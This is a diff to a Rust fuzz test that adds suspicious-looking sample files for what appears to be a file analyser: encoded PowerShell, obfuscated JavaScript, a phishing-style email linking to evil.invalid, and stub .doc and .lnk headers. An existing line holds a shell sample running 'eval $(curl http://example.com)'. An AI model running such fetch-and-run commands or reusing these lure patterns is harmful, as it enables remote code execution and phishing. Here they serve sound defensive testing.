@@ -196,6 +196,28 @@ fn fuzz_all_formats_truncated_and_corrupted() {
         ("a.mkv", b"\x1a\x45\xdf\xa3\x9f\x42\x86\x81\x01\x42\xf7\x81\x01\x42\xf2\x81\x04\x42\xf3\x81\x08\x42\x82\x84webm".to_vec()),
         ("a.sqlite", b"SQLite format 3\x00\x10\x00\x01\x01\x00\x40\x20\x20\x00\x00\x00\x01\x00\x00\x00\x01".to_vec()),
         ("a.sh", b"#!/bin/sh\neval $(curl http://example.com)\n".to_vec()),
+        ("a.ps1", b"powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ASABvAHMAdAAgACcASABpACcA\n".to_vec()),
+        ("a.js", b"const x = atob('aGVsbG8='); String.fromCharCode(65,66,67,68); 'ht'+'tp'+'://a';".to_vec()),
+        ("a.eml", b"From: a@example.org\r\nReply-To: b@evil.invalid\r\nTo: c@example.org\r\nSubject: Hi\r\nMIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary=\"B\"\r\n\r\n--B\r\nContent-Type: text/html\r\n\r\n<a href=\"https://evil.invalid\">https://example.org</a>\r\n--B--\r\n".to_vec()),
+        ("a.doc", {
+            let mut o = vec![0u8; 1024];
+            o[..8].copy_from_slice(&[0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1]);
+            o[0x1E..0x20].copy_from_slice(&9u16.to_le_bytes());
+            o[0x20..0x22].copy_from_slice(&6u16.to_le_bytes());
+            o[0x2C..0x30].copy_from_slice(&1u32.to_le_bytes());
+            o[0x30..0x34].copy_from_slice(&1u32.to_le_bytes());
+            o
+        }),
+        ("a.lnk", {
+            let mut l = vec![0u8; 96];
+            l[0..4].copy_from_slice(&0x4Cu32.to_le_bytes());
+            l[4..20].copy_from_slice(&[0x01,0x14,0x02,0x00,0x00,0x00,0x00,0x00,0xC0,0x00,0x00,0x00,0x00,0x00,0x00,0x46]);
+            l[20..24].copy_from_slice(&0x20u32.to_le_bytes());
+            l[76..78].copy_from_slice(&4u16.to_le_bytes());
+            l[78..82].copy_from_slice(b"test");
+            l
+        }),
+        ("a.puzzle.txt", "<~87cURD]j7BEbo80~> 2m1b9h3d7X9z1k4m }1_tset{galf\u{200B}\u{200C}\u{200B}\u{200C}".as_bytes().to_vec()),
         ("a.b64", b"RkxBR3t0ZXN0X2Z1enp9".to_vec()),
         ("a.txt", b"-----BEGIN RSA PRIVATE KEY-----\nabc\n-----END RSA PRIVATE KEY-----\n".to_vec()),
         ("a.empty", vec![]),
